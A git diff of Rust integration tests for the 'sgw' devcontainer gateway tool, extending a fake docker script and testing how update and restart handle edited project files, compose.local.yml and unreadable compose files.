@@ -31,8 +31,23 @@ fn fixture() -> Fixture {
     let script = format!(
         r#"#!/usr/bin/env bash
 # every call: argv on one line (a script's newlines as \n), then stdin (if any) marked
+EMPTY='{{"services":{{}}}}'
 l=$*; printf '%s\n' "${{l//$'\n'/\\n}}" >> "{log}"
 printf 'HINTS=%s\n' "${{DOCKER_CLI_HINTS:-unset}}" >> "{log}"
+# #741: docker is never run from the project (a `provider:` would run ./compose from there)
+[ "$PWD" = / ] || printf 'CWD=%s\n' "$PWD" >> "{log}"
+# #741: an image's registry digests: its own repository's, or none (FAKE_NO_DIGEST: built here)
+case "$1 $2" in "image inspect")
+  img="${{@: -1}}"
+  # a running container's image, by id: pulled from the gateway's registry, or built here
+  case "$img" in sha256:*)
+    if [ -n "${{FAKE_BUILT_HERE:-}}" ]; then echo '[]'; else echo '["ghcr.io/amakata/sekimore-gw@sha256:feed"]'; fi
+    exit 0 ;; esac
+  # FAKE_NO_DIGEST_UNTIL_PULL: a tag built here, until a pull puts the registry's back
+  if [ -n "${{FAKE_NO_DIGEST:-}}" ] || {{ [ -n "${{FAKE_NO_DIGEST_UNTIL_PULL:-}}" ] && [ ! -e "{log}.pulled" ]; }}; then echo '[]'
+  else printf '["%s@sha256:feed"]\n' "${{img%:*}}"; fi
+  exit 0 ;; esac
+case "$1" in pull) touch "{log}.pulled" ;; esac
 # 0.3.0-alpha.5: the relay's maint and ready; a gateway from before has neither (clap's 2)
 case "$*" in *"sekimore-relay maint --help"*|*"sekimore-relay ready"*)
   [ -n "${{FAKE_OLD_GATEWAY:-}}" ] && exit 2; exit 0 ;; esac
@@ -79,6 +94,29 @@ if [ "$1" = cp ]; then
   fi
   exec tar -cf - -C "$(dirname "$src")" "$(basename "$src")"
 fi
+# #741: the approvals' one-shot container: the volume it is on (FAKE_NO_VOLUME: not there), and
+# `approvals list` answering FAKE_APPROVALS (else what `approvals add` kept, as the database
+# would) on the volume FAKE_APPROVALS_ON (any when unset); FAKE_NO_APPROVALS: an image without
+# the subcommand; FAKE_ADD_LOST: an add that keeps nothing. Its stdin is logged
+case "$1 $2" in "volume inspect") [ -n "${{FAKE_NO_VOLUME:-}}" ] && {{ echo "Error: no such volume: $5" >&2; exit 1; }}; echo "$5"; exit 0 ;; esac
+if [ "$1" = run ]; then case "$*" in *" approvals "*)
+  case "$*" in *" -i "*) {{ cat; echo; }} | sed 's/^/STDIN: /' >> "{log}" ;; esac
+  [ -n "${{FAKE_NO_APPROVALS:-}}" ] && {{ echo "error: unrecognized subcommand 'approvals'" >&2; exit 2; }}
+  case "$*" in
+    *" approvals list "*)
+      on=${{FAKE_APPROVALS_ON:-}}
+      if [ -z "$on" ] || case "$*" in *" -v $on:/data "*) true ;; *) false ;; esac; then
+        if [ -n "${{FAKE_APPROVALS:-}}" ]; then printf '%s\n' "$FAKE_APPROVALS"
+        elif [ -e "{log}.approved" ]; then printf '[%s]\n' "$(paste -sd, "{log}.approved")"
+        else echo '[]'; fi
+      else echo '[]'; fi ;;
+    *" approvals add "*) [ -n "${{FAKE_ADD_FAIL:-}}" ] && {{ echo "disk full" >&2; exit 1; }}
+      h=; m=; prev=; for a in "$@"; do case $prev in --hash) h=$a ;; --mac) m=$a ;; esac; prev=$a; done
+      [ -n "${{FAKE_ADD_LOST:-}}" ] || printf '{{"hash":"%s","mac":"%s"}}\n' "$h" "$m" >> "{log}.approved"
+      echo approved ;;
+  esac
+  exit 0 ;;
+esac; fi
 # #760: a probe container in dev's network (`docker run … sh -c <script> sh <args>`). Its stdin
 # is logged. With FAKE_FULL the network behaves: the relay answers at the gateway's address
 # (172.18.0.2) on the port the gateway reports, for the host key it holds and dev's key and
@@ -178,8 +216,50 @@ case "$*" in *SEKIMORE_CONFIG_PATH*) printf '%b' "${{FAKE_CONFIG:-}}"; exit 0 ;;
 case "$*" in *"config --format json"*|*"config --services"*)
   [ -n "${{FAKE_COMPOSE_FAIL:-}}" ] && {{ echo "no configuration file provided: not found" >&2; exit 1; }} ;; esac
 case "$*" in *"config --services"*) printf '%b' "${{FAKE_SERVICES:-}}"; exit 0 ;; esac
+# #741: the unsafe settings: sgw's own files (.sgw-baseline.*) are FAKE_BASELINE_JSON, the
+# files update --apply is about to write (.sgw-next.*) and the stack's are FAKE_COMPOSE_JSON;
+# both default to the same empty compose, which holds nothing unsafe
+# #741: the env file sgw's own files are read with, as it was (it is gone afterwards)
+case "$*" in *"/.sgw-baseline.env "*)
+  prev=; for a in "$@"; do [ "$prev" = --env-file ] && printf 'BASEENV: %s\n' "$(tr '\n' ' ' < "$a")" >> "{log}"; prev=$a; done ;; esac
+# #741: the env files, unresolved (FAKE_UNRESOLVED_JSON), and the services' config hashes
+# (FAKE_CONFIG_HASHES) against the running containers' (FAKE_RUNNING_HASHES, `service\thash`);
+# the output's form is from memory of Compose, not read off a real one
+# a file only a running container was made with (dev-extra.yml): FAKE_COMPOSE_JSON_EXTRA; the
+# read with no variable put in: FAKE_RAW_JSON
+case "$*" in *"/dev-extra.yml "*"config --format json"*)
+  [ -n "${{FAKE_COMPOSE_JSON_EXTRA:-}}" ] && {{ printf '%b' "$FAKE_COMPOSE_JSON_EXTRA"; exit 0; }} ;; esac
+case "$*" in *"config --format json --no-interpolate"*)
+  [ -n "${{FAKE_RAW_JSON:-}}" ] && {{ printf '%b' "$FAKE_RAW_JSON"; exit 0; }} ;; esac
+case "$*" in *"config --format json --no-env-resolution"*)
+  [ -n "${{FAKE_UNRESOLVED_JSON:-}}" ] && {{ printf '%b' "$FAKE_UNRESOLVED_JSON"; exit 0; }} ;; esac
+# a container's own files (its labels): one with override.yml among them is answered by
+# FAKE_CONFIG_HASHES_OVERRIDE; one with gone.yml among them cannot be read
+case "$*" in *"config --hash"*)
+  case "$*" in *"/gone.yml "*) echo "open gone.yml: no such file or directory" >&2; exit 1 ;; esac
+  case "$*" in *"/override.yml "*) printf '%b' "${{FAKE_CONFIG_HASHES_OVERRIDE:-}}"; exit 0 ;; esac
+  printf '%b' "${{FAKE_CONFIG_HASHES:-}}"; exit 0 ;; esac
+# the running containers' services and ids: FAKE_RUNNING_IMAGES (`service\tid`)
+case "$1 $2 $*" in "ps --filter"*'service"}}}}'?'{{{{.ID}}}}') printf '%b' "${{FAKE_RUNNING_IMAGES:-}}"; exit 0 ;; esac
+# FAKE_RUNNING_HASHES_LATER: what runs once the gateway was recreated or restarted
+case "$1 $2" in "ps --filter")
+  if [ -e "{log}.acted" ] && [ -n "${{FAKE_RUNNING_HASHES_LATER:-}}" ]; then printf '%b' "$FAKE_RUNNING_HASHES_LATER"; exit 0; fi
+  printf '%b' "${{FAKE_RUNNING_HASHES:-}}"; exit 0 ;; esac
+case "$*" in *"/.sgw-baseline."*"config --format json"*)
+  printf '%b' "${{FAKE_BASELINE_JSON:-${{FAKE_COMPOSE_JSON:-$EMPTY}}}}"; exit 0 ;; esac
+case "$*" in *"/.sgw-next."*"config --format json"*)
+  printf '%b' "${{FAKE_COMPOSE_JSON:-$EMPTY}}"; exit 0 ;; esac
+# #741: `sgw update --migrate --apply` compares the files it would write (in a directory
+# sgw-migrate-* of the host's) with the project's own; FAKE_COMPOSE_JSON_AFTER is what compose
+# says of the first
+case "$*" in *"/sgw-migrate-"*"config --format json"*)
+  printf '%b' "${{FAKE_COMPOSE_JSON_AFTER:-${{FAKE_COMPOSE_JSON:-}}}}"; exit 0 ;; esac
 # #731: the compose as JSON; a sidecar's restart that fails
-case "$*" in *"config --format json"*) printf '%b' "${{FAKE_COMPOSE_JSON:-}}"; exit 0 ;; esac
+# #741: FAKE_COMPOSE_JSON_LATER is the stack's compose once the gateway was recreated or restarted
+case "$*" in *" up -d --force-recreate --remove-orphans "*|"restart cid123") touch "{log}.acted" ;; esac
+case "$*" in *"config --format json"*)
+  if [ -e "{log}.acted" ] && [ -n "${{FAKE_COMPOSE_JSON_LATER:-}}" ]; then printf '%b' "$FAKE_COMPOSE_JSON_LATER"; exit 0; fi ;; esac
+case "$*" in *"config --format json"*) printf '%b' "${{FAKE_COMPOSE_JSON:-$EMPTY}}"; exit 0 ;; esac
 case "$*" in *"config --images sekimore-gw"*) printf '%b' "${{FAKE_DECLARED_IMAGE:-}}"; exit 0 ;; esac
 case "$1 $2" in "restart sc-"*|"restart sn-"*) case " ${{FAKE_FAIL_RESTART:-}} " in *" ${{2#s?-}} "*) exit 1 ;; esac ;; esac
 # the sidecars' up: fails when told to, else the sidecars get new containers (sn- for sc-)
@@ -222,6 +302,8 @@ case "$1 $2" in
       "{{{{.Image}}}}") echo "sha256:abc" ;;
       "{{{{.Name}}}}") case "$4" in sc-*|sn-*) echo "/proj-${{4#s?-}}-1" ;; rs?-*) echo "/proj-${{4#rs?-}}-2" ;; *) echo "/proj-sekimore-gw-1" ;; esac ;;
       "{{{{.State.Status}}}}") echo running ;;
+      # #741: the volume at the gateway's /data
+      *Mounts*'"/data"'*) echo "${{FAKE_DATA_VOLUME-gateway-data-sgw-sample}}" ;;
       "{{{{.RestartCount}}}}") case " ${{FAKE_CRASHING:-}} " in *" ${{4#s?-}} "*) echo 3 ;; *) echo 0 ;; esac ;;
       # #760: each container's networks, and dev's environment
       *"println \$k"*) echo "proj_devcontainer_internal-net 172.18.0.2" ;;
@@ -291,6 +373,8 @@ fn sgw_as(program: &Path, f: &Fixture, args: &[&str]) -> Command {
         .env_remove("SEKIMORE_TOKEN")
         .env("SEKIMORE_LANG", "en")
         .env("SGW_TEST_SETTLE_MS", "0")
+        // #741: the host's key and records: the fixture's, never the real home's
+        .env("XDG_CONFIG_HOME", f._tmp.path().join("host-config"))
         .current_dir(&f.project)
         .args(args);
     c
@@ -804,7 +888,8 @@ fn restart_one_side_and_name_a_sidecar_that_failed() {
     let log = log(&f);
     assert!(log.contains("restart cid123\n"), "{log}");
     assert!(!log.contains("restart sc-"), "{log}");
-    assert!(!log.contains("config --format json"), "{log}");
+    // the sidecars are not looked for (#741's check reads the compose, as JSON, around it)
+    assert!(!log.contains("config --services"), "{log}");
 }
 
 /// #731: a sidecar's `up` that fails takes none of them for recreated (the old containers may
@@ -887,31 +972,27 @@ fn a_sidecar_with_replicas_has_each_container_named() {
     }
 }
 
-/// #731: compose that cannot read the files is said; asked for the sidecars alone, sgw exits 1
-/// rather than "nothing to do".
+/// #731, #741: compose that cannot read the files is said, and nothing is recreated or restarted:
+/// the settings that weaken isolation cannot be checked (it used to restart the gateway anyway).
 #[test]
-fn a_compose_that_cannot_be_read_is_said_and_fails_the_sidecars_alone() {
-    let f = fixture();
-    let out = sgw(&f, &["recreate", "--sidecars"])
-        .env("FAKE_COMPOSE_FAIL", "1")
-        .output()
-        .unwrap();
-    let stdout = String::from_utf8_lossy(&out.stdout);
-    let stderr = String::from_utf8_lossy(&out.stderr);
-    assert_eq!(out.status.code(), Some(1), "{stdout}{stderr}");
-    assert!(
-        stderr.contains("compose could not read the project's files")
-            && stderr.contains("no configuration file provided"),
-        "{stderr}"
-    );
-    assert!(!stdout.contains("nothing to do"), "{stdout}");
-    let f = fixture();
-    let out = sgw(&f, &["restart"])
-        .env("FAKE_COMPOSE_FAIL", "1")
-        .output()
-        .unwrap();
-    assert!(out.status.success(), "the gateway was restarted");
-    assert!(String::from_utf8_lossy(&out.stderr).contains("compose could not read"));
+fn a_compose_that_cannot_be_read_stops_recreate_and_restart() {
+    for cmd in [&["recreate", "--sidecars"][..], &["restart"]] {
+        let f = fixture();
+        let out = sgw(&f, cmd).env("FAKE_COMPOSE_FAIL", "1").output().unwrap();
+        let stdout = String::from_utf8_lossy(&out.stdout);
+        let stderr = String::from_utf8_lossy(&out.stderr);
+        assert_eq!(out.status.code(), Some(1), "{cmd:?}: {stdout}{stderr}");
+        assert!(
+            stderr.contains("docker compose config could not read the project's files")
+                && stderr.contains("no configuration file provided")
+                && stderr.contains("Nothing was done"),
+            "{stderr}"
+        );
+        assert!(!stdout.contains("nothing to do"), "{stdout}");
+        let log = log(&f);
+        assert!(!log.contains(" up -d"), "{log}");
+        assert!(!log.contains("restart cid123"), "{log}");
+    }
 }
 
 /// #731: the sidecars alone, with the compose declaring a gateway image other than the running
@@ -1663,8 +1744,8 @@ fn record(dir: &Path, path: &str, sha: &str) {
 }
 
 /// #750: an existing project's compose that publishes the Web UI as `"8080:8080"`. As an older
-/// sgw wrote it, `update --apply` moves it to loopback; edited (a moved host port), it is the
-/// project's and the loopback publish comes as `.sgw-new` beside it (`verify` warns on what the
+/// sgw wrote it, `update --apply` moves it to loopback; edited (a moved host port), `--apply`
+/// stops and says the change goes in compose.local.yml (#741; `verify` warns on what the
 /// running gateway publishes: verify_warns_when_the_web_ui_is_published_beyond_loopback).
 #[test]
 fn update_moves_an_unedited_compose_to_the_loopback_publish() {
@@ -1699,18 +1780,25 @@ fn update_moves_an_unedited_compose_to_the_loopback_publish() {
         template,
         "{stdout}"
     );
-    // edited: the host port moved; the project's file stays, the template comes beside it
+    // edited: the host port moved; the apply stops, and the project's file stays
     let moved = template.replace(loopback, "- \"8091:8080\"");
     std::fs::write(&compose, &moved).unwrap();
     record(&dir, ".devcontainer/docker-compose.yml", &sha(&older));
-    let stdout = apply();
-    assert_eq!(
-        std::fs::read_to_string(&compose).unwrap(),
-        moved,
-        "{stdout}"
+    let out = sgw(&f, &["update", "--apply", "--offline", "--yes"])
+        .current_dir(&dir)
+        .env("FAKE_WD", dir.join(".devcontainer"))
+        .output()
+        .unwrap();
+    let (stdout, stderr) = text(&out);
+    assert_eq!(out.status.code(), Some(1), "{stdout}{stderr}");
+    assert!(
+        stderr.contains(
+            ".devcontainer/docker-compose.yml: move your change to .devcontainer/compose.local.yml"
+        ),
+        "{stderr}"
     );
-    let beside = std::fs::read_to_string(compose.with_extension("yml.sgw-new")).unwrap();
-    assert!(beside.contains(loopback), "{beside}");
+    assert_eq!(std::fs::read_to_string(&compose).unwrap(), moved);
+    assert!(!compose.with_extension("yml.sgw-new").exists());
 }
 
 /// `update` on a project the same sgw wrote: everything current. With older pins: the tags
@@ -1762,18 +1850,22 @@ fn update_reports_and_applies_against_the_embedded_template() {
     let older = "#!/bin/sh\n# post-create of an older version\n";
     std::fs::write(&post_create, older).unwrap();
     record(&dir, ".devcontainer/scripts/post-create.sh", &sha(older));
-    // "yours": .gitignore edited, and this version's template is what was recorded — left alone
+    // #741: the project's own files: edited, and never a line of the table nor written
     let gitignore = dir.join(".devcontainer/.gitignore");
     let mine = std::fs::read_to_string(&gitignore).unwrap() + "# mine\n";
     std::fs::write(&gitignore, &mine).unwrap();
-    // "conflict": the splash edited, and recorded as something else — .sgw-new beside it
     let splash = dir.join(".devcontainer/zsh-config/rc.d/99-splash.zsh");
     std::fs::write(&splash, "echo mine\n").unwrap();
-    record(
-        &dir,
-        ".devcontainer/zsh-config/rc.d/99-splash.zsh",
-        &sha("older\n"),
-    );
+    // devcontainer.json as a version before #741 wrote it: without compose.local.yml, which is
+    // not there either; both are written, the project's compose first
+    let dcj = dir.join(".devcontainer/devcontainer.json");
+    let before_741 = std::fs::read_to_string(&dcj)
+        .unwrap()
+        .replace(", \"compose.local.yml\"]", "]");
+    std::fs::write(&dcj, &before_741).unwrap();
+    record(&dir, ".devcontainer/devcontainer.json", &sha(&before_741));
+    let compose_local = dir.join(".devcontainer/compose.local.yml");
+    std::fs::remove_file(&compose_local).unwrap();
 
     let out = sgw(&f, &["update", "--offline"])
         .current_dir(&dir)
@@ -1797,20 +1889,27 @@ fn update_reports_and_applies_against_the_embedded_template() {
         "{stdout}"
     );
     assert!(
-        line(".devcontainer/.gitignore").contains("yours"),
-        "{stdout}"
-    );
-    // config.yml is the project's own and has no line of its own; its template is the sample
-    assert!(
-        !stdout.contains(".devcontainer/config/config.yml "),
-        "update says nothing about the file it never writes: {stdout}"
-    );
-    assert!(
-        line(".devcontainer/zsh-config/rc.d/99-splash.zsh").contains(".sgw-new"),
+        line(".devcontainer/devcontainer.json").contains("changes"),
         "{stdout}"
     );
     assert!(
-        line(".devcontainer/docker-compose.yml").contains("yours"),
+        line(".devcontainer/compose.local.yml")
+            .contains("new — the project's own compose settings"),
+        "{stdout}"
+    );
+    for own in [
+        ".devcontainer/.gitignore",
+        ".devcontainer/zsh-config/rc.d/99-splash.zsh",
+        // config.yml is the project's own and has no line of its own; its template is the sample
+        ".devcontainer/config/config.yml ",
+    ] {
+        assert!(
+            !stdout.contains(own),
+            "update says nothing about a file it never writes: {stdout}"
+        );
+    }
+    assert!(
+        line(".devcontainer/docker-compose.yml").contains("rewritten"),
         "the tag line: {stdout}"
     );
     assert!(stdout.contains("To apply: sgw update --apply"), "{stdout}");
@@ -1841,10 +1940,13 @@ fn update_reports_and_applies_against_the_embedded_template() {
         stdout.contains("wrote .devcontainer/scripts/post-create.sh"),
         "{stdout}"
     );
-    assert!(
-        stdout.contains("wrote .devcontainer/zsh-config/rc.d/99-splash.zsh.sgw-new"),
-        "{stdout}"
-    );
+    let at_local = stdout
+        .find("wrote .devcontainer/compose.local.yml")
+        .unwrap_or_else(|| panic!("{stdout}"));
+    let at_dcj = stdout
+        .find("wrote .devcontainer/devcontainer.json")
+        .unwrap_or_else(|| panic!("{stdout}"));
+    assert!(at_local < at_dcj, "the listed file first: {stdout}");
     assert!(stdout.contains("wrote sgw.toml"), "{stdout}");
     assert!(std::fs::read_to_string(&compose)
         .unwrap()
@@ -1857,6 +1959,10 @@ fn update_reports_and_applies_against_the_embedded_template() {
         older,
         "overwritten"
     );
+    assert!(std::fs::read_to_string(&dcj)
+        .unwrap()
+        .contains("\"compose.local.yml\"]"));
+    assert!(compose_local.is_file());
     assert_eq!(
         std::fs::read_to_string(&gitignore).unwrap(),
         mine,
@@ -1867,35 +1973,29 @@ fn update_reports_and_applies_against_the_embedded_template() {
         "echo mine\n",
         "left alone"
     );
-    assert!(splash.with_extension("zsh.sgw-new").is_file());
+    assert!(!stdout.contains("sgw-new"), "{stdout}");
     assert!(
         log(&f).contains(" up -d --force-recreate --remove-orphans sekimore-gw"),
         "the gateway was recreated"
     );
     assert!(stdout.contains("Rebuild Container"), "{stdout}");
-    assert!(
-        stdout.contains("99-splash.zsh.sgw-new"),
-        "the merge is left for the operator: {stdout}"
-    );
-    // and now: the edited files are "yours" against the new baseline, nothing to apply
+    // and now: nothing to apply
     let out = sgw(&f, &["update", "--offline"])
         .current_dir(&dir)
         .output()
         .unwrap();
     assert!(String::from_utf8_lossy(&out.stdout).contains("Everything is up to date."));
-    // --force overwrites the conflict instead
-    std::fs::write(&splash, "echo mine\n").unwrap();
-    record(
-        &dir,
-        ".devcontainer/zsh-config/rc.d/99-splash.zsh",
-        &sha("older\n"),
-    );
-    let out = sgw(&f, &["update", "--apply", "--offline", "--yes", "--force"])
+    // the project's compose.local.yml, once there, is never written again
+    std::fs::write(&compose_local, "services: {}\n").unwrap();
+    let out = sgw(&f, &["update", "--apply", "--offline", "--yes"])
         .current_dir(&dir)
         .output()
         .unwrap();
     assert!(out.status.success());
-    assert_ne!(std::fs::read_to_string(&splash).unwrap(), "echo mine\n");
+    assert_eq!(
+        std::fs::read_to_string(&compose_local).unwrap(),
+        "services: {}\n"
+    );
 }
 
 /// A project from the mise era: `.devcontainer/sgw/` and a mise.toml that includes it. `update
@@ -1949,7 +2049,8 @@ fn update_moves_a_project_off_the_mise_layer() {
         "{stdout}"
     );
     assert!(stdout.contains("notes.txt"), "{stdout}");
-    let out = sgw(&f, &["update", "--apply", "--offline", "--yes"])
+    // (forced past the edited devcontainer.json, which stops it first: below)
+    let out = sgw(&f, &["update", "--apply", "--offline", "--yes", "--force"])
         .current_dir(&dir)
         .output()
         .unwrap();
@@ -1957,8 +2058,20 @@ fn update_moves_a_project_off_the_mise_layer() {
     assert!(String::from_utf8_lossy(&out.stderr).contains("notes.txt"));
     assert!(old.is_dir() && mise.is_file());
     std::fs::remove_file(old.join("notes.txt")).unwrap();
-    // now it goes
+    // #741: devcontainer.json is sgw's, and its start line was edited: the apply stops there
     let out = sgw(&f, &["update", "--apply", "--offline", "--yes"])
+        .current_dir(&dir)
+        .output()
+        .unwrap();
+    assert_eq!(out.status.code(), Some(1));
+    assert!(
+        String::from_utf8_lossy(&out.stderr).contains("devcontainer.local.json"),
+        "{}",
+        String::from_utf8_lossy(&out.stderr)
+    );
+    assert!(old.is_dir() && mise.is_file());
+    // now it goes, with this version's devcontainer.json
+    let out = sgw(&f, &["update", "--apply", "--offline", "--yes", "--force"])
         .current_dir(&dir)
         .output()
         .unwrap();
@@ -2140,11 +2253,12 @@ fn self_update_replaces_the_running_binary_from_the_release() {
 
 // ---- #300: a template that changed only in its pin ----
 
-/// The project edited its Dockerfile and compose (most do), and the new version's template
-/// differs from the recorded one only in the version pin — which `--apply` rewrites in the
-/// project's files anyway. That is "yours", not a conflict, and no `.sgw-new` is written.
+/// #741: a file of sgw's that a project edited (most edited the Dockerfile) is never overwritten
+/// unasked: `update` names it and where its change goes, `--apply` stops with nothing written,
+/// and `--force` overwrites it. A file that differs only in its pins, the Debian or what an older
+/// sgw recorded is not an edit, and is rewritten.
 #[test]
-fn a_template_that_changed_only_in_its_pin_leaves_an_edited_file_alone() {
+fn an_edited_file_of_sgw_s_stops_the_apply_until_it_is_moved_or_forced() {
     let f = fixture();
     let dir = f._tmp.path().join("pin");
     let out = sgw(&f, &["init", dir.to_str().unwrap()]).output().unwrap();
@@ -2159,46 +2273,105 @@ fn a_template_that_changed_only_in_its_pin_leaves_an_edited_file_alone() {
     );
     assert_ne!(previous, as_written, "the template carries the pin");
     record(&dir, ".devcontainer/Dockerfile", &sha(&previous));
-    // sgw.toml says the previous version wrote it, and the project edited it since
     legacy_toml(&dir, "0.2.40");
-    std::fs::write(&dockerfile, format!("{previous}\n# mine: build deps\n")).unwrap();
-
+    // only the pin: sgw's, rewritten
+    std::fs::write(&dockerfile, &previous).unwrap();
     let out = sgw(&f, &["update", "--offline"])
         .current_dir(&dir)
         .output()
         .unwrap();
     let stdout = String::from_utf8_lossy(&out.stdout);
-    let line = stdout
-        .lines()
-        .find(|l| l.contains(".devcontainer/Dockerfile"))
-        .unwrap_or_else(|| panic!("no Dockerfile line in {stdout}"));
-    assert!(line.contains("yours"), "pin-only change is yours: {line}");
-    // #634: and said to be the pins, which --apply rewrites, not "this version does not change it"
+    let line = |stdout: &str, file: &str| {
+        stdout
+            .lines()
+            .find(|l| l.trim_start().starts_with(file))
+            .unwrap_or_else(|| panic!("no {file} line in {stdout}"))
+            .to_string()
+    };
     assert!(
-        line.contains("this version changes only its pins, which --apply rewrites"),
-        "{line}"
+        line(&stdout, ".devcontainer/Dockerfile").contains("rewritten"),
+        "{stdout}"
     );
-    assert!(!line.contains("sgw-new"), "{line}");
-
+    // edited since: named, with where the change goes
+    std::fs::write(&dockerfile, format!("{previous}\n# mine: build deps\n")).unwrap();
+    let compose = dir.join(".devcontainer/docker-compose.yml");
+    let compose_before = std::fs::read_to_string(&compose).unwrap();
+    std::fs::write(&compose, format!("{compose_before}# mine\n")).unwrap();
+    let out = sgw(&f, &["update", "--offline"])
+        .current_dir(&dir)
+        .output()
+        .unwrap();
+    assert!(out.status.success());
+    let stdout = String::from_utf8_lossy(&out.stdout);
+    assert!(
+        line(&stdout, ".devcontainer/Dockerfile")
+            .contains("edited — sgw rewrites this file now: move your change to .devcontainer/Dockerfile.local"),
+        "{stdout}"
+    );
+    assert!(
+        line(&stdout, ".devcontainer/docker-compose.yml")
+            .contains("move your change to .devcontainer/compose.local.yml"),
+        "{stdout}"
+    );
+    assert!(stdout.contains("ARG SGW_BASE"), "{stdout}");
+    assert!(
+        stdout.contains("sgw update --migrate shows what it would move")
+            && stdout.contains("then sgw update --apply --force"),
+        "{stdout}"
+    );
+    assert!(!stdout.contains("sgw-new"), "{stdout}");
+    assert!(
+        !stdout.contains("To apply:"),
+        "an apply would stop: {stdout}"
+    );
+    // --apply: stops, and nothing is written, the pins and sgw.toml included
+    let toml_before = std::fs::read_to_string(dir.join("sgw.toml")).unwrap();
+    let pins_before = every_pin(&dir);
     let out = sgw(&f, &["update", "--apply", "--yes", "--offline"])
         .current_dir(&dir)
         .output()
         .unwrap();
+    let (stdout, stderr) = text(&out);
+    assert_eq!(out.status.code(), Some(1), "{stdout}{stderr}");
     assert!(
-        out.status.success(),
-        "{}",
-        String::from_utf8_lossy(&out.stderr)
+        stderr.contains(".devcontainer/Dockerfile: copy it to .devcontainer/Dockerfile.local"),
+        "{stderr}"
     );
+    assert!(stderr.contains("Nothing was changed."), "{stderr}");
     assert!(
-        !dir.join(".devcontainer/Dockerfile.sgw-new").exists(),
-        "nothing to take, nothing written beside"
+        std::fs::read_to_string(&dockerfile)
+            .unwrap()
+            .contains("# mine: build deps"),
+        "the edit stays"
     );
-    let now = std::fs::read_to_string(&dockerfile).unwrap();
-    assert!(now.contains("# mine: build deps"), "the edit stays: {now}");
+    assert_eq!(
+        std::fs::read_to_string(dir.join("sgw.toml")).unwrap(),
+        toml_before
+    );
+    assert_eq!(every_pin(&dir), pins_before);
+    assert!(!dir.join(".devcontainer/Dockerfile.sgw-new").exists());
     assert!(
-        now.contains(&format!("sgw-devcontainer-base:{version}")),
-        "the pin moved: {now}"
+        !log(&f).contains("--force-recreate"),
+        "nothing was recreated"
     );
+    // --force: this version's files, and the record of them
+    let out = sgw(&f, &["update", "--apply", "--yes", "--offline", "--force"])
+        .current_dir(&dir)
+        .output()
+        .unwrap();
+    let (stdout, stderr) = text(&out);
+    assert!(out.status.success(), "{stdout}{stderr}");
+    assert!(
+        stdout.contains("edited — overwritten (--force)"),
+        "{stdout}"
+    );
+    assert_eq!(std::fs::read_to_string(&dockerfile).unwrap(), as_written);
+    assert_eq!(std::fs::read_to_string(&compose).unwrap(), compose_before);
+    let out = sgw(&f, &["update", "--offline"])
+        .current_dir(&dir)
+        .output()
+        .unwrap();
+    assert!(String::from_utf8_lossy(&out.stdout).contains("Everything is up to date."));
 }
 
 /// #645: every pin of the gateway's image and the base's in the project's files, as `(file, tag)`.
@@ -2356,7 +2529,7 @@ fn a_sidecar_left_behind_is_moved_by_the_next_apply() {
         .lines()
         .find(|l| l.contains(".devcontainer/docker-compose.relay.yml"))
         .unwrap_or_else(|| panic!("no relay line in {stdout}"));
-    assert!(line.contains("only its pins"), "{line}");
+    assert!(line.contains("rewritten"), "{line}");
 
     let out = sgw(&f, &["update", "--apply", "--yes", "--offline"])
         .current_dir(&dir)
@@ -2458,14 +2631,26 @@ fn init_on_trixie_differs_from_the_plain_template_only_in_the_base_tag() {
     let template = Path::new(env!("CARGO_MANIFEST_DIR")).join("templates/devcontainer");
     let read = |d: &Path, p: &str| std::fs::read_to_string(d.join(p)).unwrap();
     for p in [
-        ".devcontainer/docker-compose.yml",
         ".devcontainer/devcontainer.json",
+        ".devcontainer/compose.local.yml",
         ".devcontainer/scripts/post-create.sh",
         ".devcontainer/config/config.yml",
         "sgw.toml",
     ] {
         assert_eq!(read(&plain, p), read(&trixie, p), "{p}");
     }
+    // #741: the base for a Dockerfile.local (SGW_BASE) is on the same Debian
+    let compose = ".devcontainer/docker-compose.yml";
+    assert_eq!(
+        read(&trixie, compose),
+        read(&plain, compose).replace(
+            &format!("sgw-devcontainer-base:{version}\n"),
+            &format!("sgw-devcontainer-base:{version}-trixie\n")
+        )
+    );
+    assert!(read(&trixie, compose).contains(&format!(
+        "SGW_BASE: ghcr.io/amakata/sgw-devcontainer-base:{version}-trixie\n"
+    )));
     let df = ".devcontainer/Dockerfile";
     assert_eq!(
         read(&plain, df),
@@ -2615,11 +2800,41 @@ fn choosing_trixie_by_hand_is_not_an_edit_of_the_template() {
         .output()
         .unwrap();
     let stdout = String::from_utf8_lossy(&out.stdout);
-    let line = stdout
-        .lines()
-        .find(|l| l.contains(".devcontainer/Dockerfile"))
-        .unwrap_or_else(|| panic!("no Dockerfile line in {stdout}"));
-    assert!(line.ends_with("same"), "{line}");
+    let line = |stdout: &str, file: &str| {
+        stdout
+            .lines()
+            .find(|l| l.trim_start().starts_with(file))
+            .unwrap_or_else(|| panic!("no {file} line in {stdout}"))
+            .to_string()
+    };
+    assert!(
+        line(&stdout, ".devcontainer/Dockerfile").ends_with("same"),
+        "{stdout}"
+    );
+    // #741: the compose file's SGW_BASE follows the Debian the FROM line names
+    assert!(
+        line(&stdout, ".devcontainer/docker-compose.yml").contains("rewritten"),
+        "{stdout}"
+    );
+    let out = sgw(&f, &["update", "--apply", "--offline"])
+        .current_dir(&dir)
+        .output()
+        .unwrap();
+    assert!(
+        out.status.success(),
+        "{}",
+        String::from_utf8_lossy(&out.stderr)
+    );
+    assert!(
+        std::fs::read_to_string(dir.join(".devcontainer/docker-compose.yml"))
+            .unwrap()
+            .contains(&format!("sgw-devcontainer-base:{version}-trixie\n")),
+    );
+    let out = sgw(&f, &["update", "--offline"])
+        .current_dir(&dir)
+        .output()
+        .unwrap();
+    let stdout = String::from_utf8_lossy(&out.stdout);
     assert!(stdout.contains("Everything is up to date."), "{stdout}");
 }
 
@@ -2906,8 +3121,14 @@ fn update_raises_a_tracked_language_image_and_leaves_a_legacy_one() {
         .unwrap()
         .status
         .success());
-    let dockerfile = dir.join(".devcontainer/Dockerfile");
-    let text = std::fs::read_to_string(&dockerfile).unwrap();
+    // #741: the language images are the project's, in its Dockerfile.local
+    let dockerfile = dir.join(".devcontainer/Dockerfile.local");
+    let text = std::fs::read_to_string(dir.join(".devcontainer/Dockerfile"))
+        .unwrap()
+        .replace(
+            &format!("FROM ghcr.io/amakata/sgw-devcontainer-base:{version}\n"),
+            "ARG SGW_BASE\nFROM ${SGW_BASE}\n",
+        );
     std::fs::write(
         &dockerfile,
         format!(
@@ -2915,6 +3136,12 @@ fn update_raises_a_tracked_language_image_and_leaves_a_legacy_one() {
         ),
     )
     .unwrap();
